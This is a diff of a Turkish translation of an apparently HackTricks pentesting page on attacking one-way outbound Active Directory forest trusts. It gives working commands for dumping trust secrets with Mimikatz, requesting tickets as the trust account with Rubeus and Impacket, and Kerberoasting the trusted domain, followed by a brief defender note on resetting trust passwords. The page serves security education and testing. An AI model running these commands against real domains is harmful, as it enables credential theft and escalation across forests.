@@ -1,12 +1,13 @@
-# Harici Forest Domain - Tek Yönlü (Outbound)
+# <span class="translation-source-anchor" id="external-forest-domain---one-way-outbound"></span>Harici Orman Etki Alanı - Tek Yönlü (Giden)
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Bu senaryoda **domain'iniz**, **farklı bir domain/forest** içindeki principal'lara bazı **yetkiler** **trust** etmektedir.
+Bu senaryoda **etki alanınız** , **farklı bir etki alanı/ormandaki** sorumlulara bazı **ayrıcalıkları** **güvenir** .
 
-## Enumeration
+## <span class="translation-source-anchor" id="enumeration"></span>Numaralandırma
 
-### Outbound Trust
+### <span class="translation-source-anchor" id="outbound-trust"></span>Giden Güven İlişkisi
+
 ```bash
 # Notice Outbound trust
 Get-DomainTrust
@@ -28,46 +29,58 @@ MemberName              : S-1-5-21-1028541967-2937615241-1935644758-1115
 MemberDistinguishedName : CN=S-1-5-21-1028541967-2937615241-1935644758-1115,CN=ForeignSecurityPrincipals,DC=DOMAIN,DC=LOCAL
 ## Note how the members aren't from the current domain (ConvertFrom-SID won't work)
 ```
-AD modülü mevcutsa, **Trusted Domain Object (TDO)** nesnesini doğrudan da inceleyin. Bu, kolay yolun **FSP/group abuse** mu yoksa **trust-account abuse** mu olduğuna karar verirken daha sonra ihtiyaç duyacağınız ham LDAP tabanlı trust verilerini sağlar:
+
+AD modülüne erişiminiz varsa, **Trusted Domain Object (TDO)** nesnesini doğrudan da inceleyin. Bu, daha sonra kolay yolun **FSP/grup kötüye kullanımı** mı yoksa **güven hesabı kötüye kullanımı** mı olduğuna karar verirken ihtiyaç duyacağınız ham LDAP tabanlı güven ilişkisi verilerini sağlar:
+
 ```powershell
 # Enumerate the TDO created for the foreign forest/domain
 Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -SearchBase "CN=System,$((Get-ADDomain).DistinguishedName)" -Properties trustDirection,trustType,trustAttributes,flatName,securityIdentifier,whenCreated,whenChanged |
-Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
+  Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
 
 # Fast trust hygiene check from the outbound side
 Get-ADTrust -Identity ext.local -Properties ForestTransitive,SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation
 ```
-Ayrıca `CN=ForeignSecurityPrincipals` içindeki foreign principal'lara gerçekte nerelerde erişim verildiğini de listelemelisiniz. Yaygın kazanımlar şunlardır:
 
-- Mevcut domain'inizdeki bir server/DC üzerinde **Local admin**
-- Kullanıcılar/bilgisayarlar/GPO'lar üzerinde ACL'lere sahip bir **custom domain group** üyeliği
-- Daha sonra trust yapılandırması buna izin veriyorsa [RBCD](resource-based-constrained-delegation.md) hâline gelebilecek **computer objects** değiştirme hakları
+`CN=ForeignSecurityPrincipals` içindeki yabancı sorumlulara nerelerde erişim verildiğini de numaralandırmalısınız. Yaygın fırsatlar şunlardır:
 
-## Trust Account Attack
+- Geçerli etki alanınızdaki bir sunucuda/DC'de **yerel yönetici** olmak
+- Kullanıcılar/bilgisayarlar/GPO'lar üzerinde ACL'leri bulunan bir **özel etki alanı grubuna** üyelik
+- Daha sonra güven yapılandırması izin veriyorsa [RBCD](resource-based-constrained-delegation.md)'ye dönüşebilecek **bilgisayar nesnelerini** değiştirme hakları
 
-Domain/forest **B**'den domain/forest **A**'ya (**B trusts A**) one-way trust oluşturulduğunda, **B** için bir **trust account** **A** içinde oluşturulur. **A**'nın outbound-trust görünümünde bu kullanışlıdır; çünkü daha sonra **B**'yi (trusting side) compromise ederseniz, trust secret'ı oradan dump edebilir ve `B$` olarak **A**'ya geri authenticate olabilirsiniz.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="trust-account-attack"></span>Güven Hesabına Saldırı
 
-Burada anlaşılması gereken kritik nokta, bu trust account için password ve Kerberos material'ının, aşağıdakiler kullanılarak **trusting** domain'deki bir Domain Controller'dan extract edilebilmesidir:<sup>[[1]](#references)</sup>
+Etki alanı/orman **B** 'den etki alanı/orman **A** 'ya tek yönlü güven ilişkisi oluşturulduğunda (**B, A'ya güvenir**), **B** için **A** içinde bir **güven hesabı** oluşturulur. **A**'nın giden güven ilişkisi açısından bunun yararı şudur: Daha sonra **B** 'yi (güvenen tarafı) ele geçirirseniz, oradaki güven sırrını dökebilir ve `B$` olarak kimlik doğrulayarak **A** 'ya geri bağlanabilirsiniz.<sup>[[1]](#references)</sup>
+
+Burada anlaşılması gereken kritik nokta, söz konusu güven hesabının parolasının ve Kerberos materyalinin, **güvenen** etki alanındaki bir Etki Alanı Denetleyicisinden şu komut kullanılarak çıkarılabilmesidir:<sup>[[1]](#references)</sup>
+
 ```bash
 Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.my.domain.local
 ```
-Bu, **trusted** domain içinde oluşturulan trust account'un etkin bir principal olması ve orada normal bir domain user'ın temel haklarına sahip olması sayesinde çalışır. Bu, genellikle LDAP enumerate etmeye, ticket talep etmeye ve bir sonraki escalation path'i bulmaya başlamak için yeterlidir.<sup>[[1]](#references)</sup>
 
-`ext.local` **trusting** domain ve `root.local` **trusted** domain olduğunda, `root.local` içinde `EXT$` adlı bir user account oluşturulur. `ext.local` üzerinden trust key'leri dump etmek, `root.local` üzerinde `root.local\EXT$` olarak kullanılabilecek credentials'ları ortaya çıkarır:<sup>[[1]](#references)</sup>
+Bu yöntem işe yarar; çünkü **güvenilen** etki alanında oluşturulan güven hesabı etkin bir güvenlik sorumlusudur ve sonuçta oradaki sıradan bir etki alanı kullanıcısının temel haklarına sahip olur. Bu, LDAP'ı numaralandırmaya, bilet istemeye ve sonraki ayrıcalık yükseltme yolunu bulmaya başlamak için genellikle yeterlidir.<sup>[[1]](#references)</sup>
+
+`ext.local` etki alanının **güvenen** , `root.local` etki alanının ise **güvenilen** olduğu bir senaryoda, `root.local` içinde `EXT$` adlı bir kullanıcı hesabı oluşturulur. `ext.local` içindeki güven anahtarlarının dökümü, `root.local`'a karşı `root.local\EXT$` olarak kullanılabilecek kimlik bilgilerini ortaya çıkarır:<sup>[[1]](#references)</sup>
+
 ```bash
 lsadump::trust /patch
 ```
-Bunu takiben, root.local içinde `root.local\EXT$` olarak kimlik doğrulaması yapmak için çıkarılan **RC4** anahtarını kullanın:<sup>[[1]](#references)</sup>
+
+Ardından, `root.local` içinde `root.local\EXT$` olarak kimlik doğrulamak için çıkarılan **RC4** anahtarını kullanın:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe asktgt /user:EXT$ /domain:root.local /rc4:<RC4> /dc:dc.root.local /ptt
 ```
-Ardından güvenilen domain'i bu principal olarak enumerate edin; örneğin `root.local` içindeki yüksek değerli bir SPN üzerinde Kerberoasting yaparak:<sup>[[1]](#references)</sup>
+
+Sonra bu sorumlu olarak güvenilen etki alanını numaralandırın; örneğin `root.local` içindeki yüksek değerli bir SPN'ye Kerberoast uygulayın:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe kerberoast /user:svc_sql /domain:root.local /dc:dc.root.local
 ```
-### Linux'tan
 
-**RC4** trust-account key'ini ele geçirdiyseniz, aynı yöntem Linux'tan Impacket ile çalışır:
+### <span class="translation-source-anchor" id="from-linux"></span>Linux'tan
+
+**RC4** güven hesabı anahtarını kurtardıysanız, aynı yöntemi Linux'ta Impacket ile uygulayabilirsiniz:
+
 ```bash
 python getTGT.py -dc-ip dc.root.local root.local/EXT\$ -hashes :<RC4>
 export KRB5CCNAME=EXT\$.ccache
@@ -78,41 +91,43 @@ GetUserSPNs.py -request -k -no-pass -dc-ip dc.root.local root.local/EXT\$ -outpu
 # Or reduce noise and request only one user
 GetUserSPNs.py -request-user svc_sql -k -no-pass -dc-ip dc.root.local root.local/EXT\$
 ```
-Eğer **RC4** kabul edilmezse, kurtarılan **cleartext password**'a (veya türetilmiş **AES** anahtarlarına) geri dönün ve bu foothold üzerinden her zamanki [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) ve [Kerberoast](kerberoast.md) iş akışlarını yeniden kullanın.
 
-### Key material gotchas
+**RC4** kabul edilmezse kurtarılan **açık metin parolasına** (veya türetilmiş **AES** anahtarlarına) geri dönün ve bu ilk erişim noktasından olağan [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) ve [Kerberoast](kerberoast.md) iş akışlarını kullanın.
 
-**trust keys** ile **trust-account credentials**'ı birbirine karıştırmayın:<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="key-material-gotchas"></span>Anahtar materyaliyle ilgili dikkat edilmesi gerekenler
 
-- One-way trust'ta her iki taraf da bir **TDO** saklar, ancak gerçek **`EXT$` user account** yalnızca trusted domain'da bulunur.
-- Mevcut trust-account password, TDO trust secret (`NewPassword` / current trust key) içinde yansıtılır.
-- **RC4** trust key, `asktgt` ile trust account olarak yeniden kullanılabilecek en kolay artifact'tir; varsayılan kurulumlarda bu genellikle çalışan enctype'dir, çünkü trust account'ta çoğu zaman boş bir `msDS-SupportedEncryptionTypes` bulunur.
-- **AES trust keys** açısından düşünüyorsanız, salt değerleri farklı olduğu için bunların trust-account AES keys ile birbirinin yerine kullanılamayacağını unutmayın.
+**Güven anahtarlarını** **güven hesabı kimlik bilgileriyle** karıştırmayın:<sup>[[1]](#references)</sup>
 
-Bu nedenle, bu sayfadaki teknik için dökülen **RC4** materyalini veya kurtarılan **cleartext password**'ı tercih edin.<sup>[[1]](#references)</sup>
+- Tek yönlü bir güvende her iki taraf da bir **TDO** depolar; ancak gerçek **`EXT$` kullanıcı hesabı yalnızca güvenilen etki alanında bulunur**.
+- Geçerli güven hesabı parolası, TDO güven sırrında (`NewPassword` / geçerli güven anahtarı) yansıtılır.
+- **RC4** güven anahtarı, güven hesabı olarak `asktgt` ile yeniden kullanılması en kolay artefakttır; varsayılan kurulumlarda bu genellikle çalışan şifreleme türüdür, çünkü güven hesabının `msDS-SupportedEncryptionTypes` değeri çoğunlukla boştur.
+- **AES güven anahtarlarını** düşünüyorsanız, tuz değerleri farklı olduğundan bunların güven hesabı AES anahtarlarıyla birbirinin yerine kullanılamayacağını unutmayın.
 
-### Gathering cleartext trust password
+Dolayısıyla bu sayfadaki teknik için dökümü alınmış **RC4** materyalini ya da kurtarılmış **açık metin** parolayı tercih edin.<sup>[[1]](#references)</sup>
 
-Önceki akışta **cleartext password** yerine trust hash'i kullanılmıştı (bu password da **mimikatz tarafından dump edilir**).<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="gathering-cleartext-trust-password"></span>Açık metin güven parolasını toplama
 
-Cleartext password, mimikatz çıktısındaki \[ CLEAR ] değerinin hexadecimal'den dönüştürülmesi ve null byte'ların `\x00` kaldırılmasıyla elde edilebilir:<sup>[[1]](#references)</sup>
+Önceki akışta **açık metin parola** yerine güven karması kullanılmıştı (bu parola da **mimikatz tarafından dökülür**).<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Gathering cleartext trust password: Cleartext password, mimikatz çıktısındaki ( CLEAR ) değerinin hexadecimal'den dönüştürülmesi ve null byte'ların kaldırılmasıyla elde edilebilir...](<../../images/image (938).png>)
+Açık metin parola, mimikatz'ın \[ CLEAR ] çıktısı onaltılık biçimden dönüştürülerek ve null baytları `\x00` kaldırılarak elde edilebilir:<sup>[[1]](#references)</sup>
 
-Bazen bir trust relationship oluşturulurken trust için kullanıcı tarafından bir password girilmesi gerekir. Bu demonstrasyonda key, orijinal trust password'dır ve bu nedenle human readable'dır. Key rotate olduğunda (varsayılan: her 30 günde bir), cleartext genellikle human readable olmaktan çıkar, ancak teknik olarak hâlâ kullanılabilir.<sup>[[1]](#references)</sup>
+![Güven Hesabı Saldırısı - Açık metin güven parolasını toplama: Açık metin parola, mimikatz'ın ( CLEAR ) çıktısı onaltılık biçimden dönüştürülerek ve null...](<../../images/image (938).png>)
 
-Cleartext password, trust account olarak regular authentication gerçekleştirmek için, trust account'ın Kerberos secret key'i ile TGT istemeye alternatif olarak kullanılabilir. Burada `ext.local` üzerinden `root.local` sorgulanarak `Domain Admins` üyeleri listeleniyor:<sup>[[1]](#references)</sup>
+Bazen bir güven ilişkisi oluşturulurken kullanıcının güven için bir parola girmesi gerekir. Bu gösterimde anahtar, dolayısıyla insanlar tarafından okunabilir olan özgün güven parolasıdır. Anahtar döndükçe (varsayılan: her 30 günde bir) açık metin genellikle insanlar tarafından okunamaz hâle gelir; ancak teknik olarak kullanılabilir durumda kalır.<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Gathering cleartext trust password: Cleartext password, trust account olarak regular authentication gerçekleştirmek için, TGT istemeye alternatif olarak kullanılabilir...](<../../images/image (792).png>)
+Açık metin parola, güven hesabı olarak normal kimlik doğrulaması yapmak için, güven hesabının Kerberos gizli anahtarıyla bir TGT istemeye alternatif olarak kullanılabilir. Burada, `ext.local` etki alanından `root.local` sorgulanarak `Domain Admins` üyeleri bulunuyor:<sup>[[1]](#references)</sup>
 
-### Practical limitations
+![Güven Hesabı Saldırısı - Açık metin güven parolasını toplama: Açık metin parola, güven hesabı olarak normal kimlik doğrulaması yapmak için, TGT istemeye alternatif olarak kullanılabilir...](<../../images/image (792).png>)
+
+### <span class="translation-source-anchor" id="practical-limitations"></span>Uygulamadaki kısıtlamalar
 
 > [!WARNING]
-> Trust accounts kullanışsız principal'lardır. **RUNAS / console / RDP** gibi interactive logon'lar burada beklenen yol değildir ve **NTLM** authentication denemeleri `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT` ile başarısız olabilir. Bunun yerine **Kerberos network logon** (`asktgt`, LDAP, CIFS, Kerberoast) planlayın.<sup>[[1]](#references)</sup>
+> Güven hesapları kullanımı zahmetli sorumlulardır. **RUNAS / konsol / RDP** gibi etkileşimli oturum açma yöntemleri burada beklenen yol değildir ve **NTLM** kimlik doğrulama girişimleri `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT` hatasıyla başarısız olabilir. Bunun yerine **Kerberos ağ oturum açmalarını** (`asktgt`, LDAP, CIFS, Kerberoast) planlayın.<sup>[[1]](#references)</sup>
 
-### Persistence / cleanup note
+### <span class="translation-source-anchor" id="persistence--cleanup-note"></span>Kalıcı erişim / temizleme notu
 
-Defenders, trusting domain'ın compromise edildiğini fark ederse `netdom trust ... /resetOneSide ...` ile trust secret'ı **her iki tarafta** rotate etmelidir. Operator açısından bunun önemi, **manual reset'in eski trust material'ını hemen geçersiz kılması**, normal trust-password rotation'ın ise rollover sırasında mevcut/önceki değerleri saklamaya devam etmesidir.<sup>[[2]](#references)</sup>
+Savunma ekibi, güvenen etki alanının ele geçirildiğini fark ederse `netdom trust ... /resetOneSide ...` ile güven sırrını **her iki tarafta da** değiştirmelidir. Bir operatör açısından bunun önemi şudur: **elle sıfırlama eski güven materyalini hemen geçersiz kılar**; normal güven parolası döndürme işlemi ise geçiş sırasında geçerli/önceki değerleri korur.<sup>[[2]](#references)</sup>
+
 ```bash
 # Run once from the trusted side
 netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
@@ -120,9 +135,10 @@ netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /us
 # Run once from the trusting side
 netdom trust ext.local /domain:root.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
 ```
-## Referanslar
 
-- [1] [Alanlar arasında güvenlik sınırı olarak SID filter mi? (Bölüm 7) – Trust account saldırısı – trusting'den trusted'a](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
-- [2] [AD Forest Recovery – Trust password'ını sıfırlama](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
+## <span class="translation-source-anchor" id="references"></span>Kaynaklar
+
+- [1] [Etki alanları arasında güvenlik sınırı olarak SID filtresi mi? (Bölüm 7) – Güven hesabı saldırısı – güvenenden güvenilene](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
+- [2] [AD Ormanını Kurtarma – Güven parolasını sıfırlama](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
 
 {{#include ../../banners/hacktricks-training.md}}
